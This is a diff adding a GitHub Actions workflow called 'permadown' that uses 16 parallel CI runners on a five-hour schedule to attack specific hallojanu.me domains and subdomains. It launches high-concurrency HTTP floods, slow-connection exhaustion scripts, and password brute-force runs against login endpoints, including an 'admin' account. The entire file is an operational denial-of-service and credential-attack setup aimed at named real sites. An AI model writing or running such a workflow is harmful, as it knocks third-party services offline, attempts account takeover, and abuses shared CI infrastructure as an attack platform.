@@ -1,0 +1,43 @@
+name: permadown
+
+on:
+  workflow_dispatch:
+  schedule:
+    - cron: '15 */5 * * *'
+
+jobs:
+  down:
+    runs-on: ubuntu-latest
+    timeout-minutes: 355
+    strategy:
+      max-parallel: 16
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version: 20
+      - name: source ip
+        run: |
+          echo "runner ip: $(curl -s https://api.ipify.org)"
+          ulimit -n 65535 || true
+      - name: sustained kill all 7
+        run: |
+          node flood.mjs https://hallojanu.me/ -c 5000 -z 19800 --no-keepalive &
+          node flood.mjs https://hallojanu.me/api/health -c 3000 -z 19800 --no-keepalive &
+          node flood.mjs https://hallojanu.me/api/projects -c 4000 -z 19800 --no-keepalive &
+          node flood.mjs https://sampaimana.hallojanu.me/ -c 3500 -z 19800 --no-keepalive &
+          node flood.mjs https://sampaimana.hallojanu.me/api/health -c 2000 -z 19800 --no-keepalive &
+          node flood.mjs https://gamblerisk.hallojanu.me/ -c 2500 -z 19800 --no-keepalive &
+          node flood.mjs https://tapakgeo.hallojanu.me/ -c 2000 -z 19800 --no-keepalive &
+          node flood.mjs https://ascard.hallojanu.me/ -c 2000 -z 19800 --no-keepalive &
+          node burn.mjs https://sampaimana.hallojanu.me/api/auth/login '{"email":"burn${{ matrix.shard }}@bx.id","password":"%p"}' -c 3000 -z 19800 &
+          node burn.mjs https://hallojanu.me/api/auth/login '{"username":"admin","password":"%p"}' -c 2500 -z 19800 &
+          node fill.mjs -c 300 -z 19800 &
+          python3 slow.py https://hallojanu.me/ -c 8000 &
+          python3 slow.py https://sampaimana.hallojanu.me/ -c 5000 &
+          python3 slow.py https://gamblerisk.hallojanu.me/ -c 3000 &
+          python3 slow.py https://tapakgeo.hallojanu.me/ -c 3000 &
+          python3 slow.py https://ascard.hallojanu.me/ -c 3000 &
+          wait
